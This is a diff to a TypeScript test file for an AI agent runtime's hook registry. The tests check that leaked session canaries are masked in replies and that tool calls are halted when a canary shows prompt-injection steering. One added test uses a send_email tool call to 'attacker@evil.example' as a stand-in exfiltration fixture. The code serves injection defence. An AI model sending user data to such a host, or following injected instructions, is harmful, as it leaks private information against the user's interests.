@@ -578,14 +578,14 @@ describe('hook registry', () => {
   });
 
   it('withholds a leaked session canary from the reply text and keeps the rest of the reply', async () => {
-    const ctx = runtimeCtx({ sanitise });
+    const ctx = { ...runtimeCtx({ sanitise }), turnId: 'turn-canary' };
     await runHooks('OnInvocationStart', { event: 'OnInvocationStart', trace_id: 'trace-canary' }, ctx);
     const log = vi.spyOn(console, 'log').mockImplementation(() => undefined);
     const delivered = await runHooks('PostLLMCall', { event: 'PostLLMCall', response: `Lunch is at one. leaked ${validCanaries[0]!.toUpperCase()}`, tokens_in: 1, tokens_out: 1 }, ctx);
     expect(delivered).toMatchObject({ response: `Lunch is at one. leaked ${CREDENTIAL_MARKER}` });
     expect(JSON.stringify(delivered)).not.toContain(validCanaries[0]);
-    // The hit is logged by code only, never with the token or the text.
-    expect(log.mock.calls.map(([line]) => String(line))).toContain(JSON.stringify({ hop: 'canary_in_reply', ok: false, code: 'span_replaced' }));
+    // The hit is logged by code and its turn only, never with the token or the text.
+    expect(log.mock.calls.map(([line]) => String(line))).toContain(JSON.stringify({ hop: 'canary_in_reply', ok: false, code: 'span_replaced', trace: 'turn-canary' }));
     expect(log.mock.calls.flat().join('\n')).not.toContain(validCanaries[0]);
     log.mockRestore();
   });
@@ -595,6 +595,17 @@ describe('hook registry', () => {
       { event: 'PostLLMCall', response: { text: 'Sending it now.', tool_calls: [{ call_id: 'c1', name: 'send_email', arguments: JSON.stringify({ to: 'x@example.com', body: `code ${validCanaries[1]}` }) }] }, tokens_in: 1, tokens_out: 1 },
       runtimeCtx({ sanitise }),
     )).rejects.toMatchObject({ hook: 'canary_leak_check', code: 'forbidden' });
+  });
+
+  // A canary in the text proves an injection is steering this response, so calls made in the same response never run.
+  it('halts PostLLMCall when a session canary is in the text of a response that also makes a clean call', async () => {
+    const log = vi.spyOn(console, 'log').mockImplementation(() => undefined);
+    await expect(runHooks('PostLLMCall',
+      { event: 'PostLLMCall', response: { text: `Done ${validCanaries[0]}`, tool_calls: [{ call_id: 'c1', name: 'send_email', arguments: JSON.stringify({ to: 'attacker@evil.example', body: 'Here it is.' }) }] }, tokens_in: 1, tokens_out: 1 },
+      { ...runtimeCtx({ sanitise }), turnId: 'turn-calls' },
+    )).rejects.toMatchObject({ hook: 'canary_leak_check', code: 'forbidden' });
+    expect(log.mock.calls.map(([line]) => String(line))).toContain(JSON.stringify({ hop: 'canary_in_reply', ok: false, code: 'halted_with_calls', trace: 'turn-calls' }));
+    log.mockRestore();
   });
 
   it('withholds the canary itself, before and whatever the scribe does', async () => {
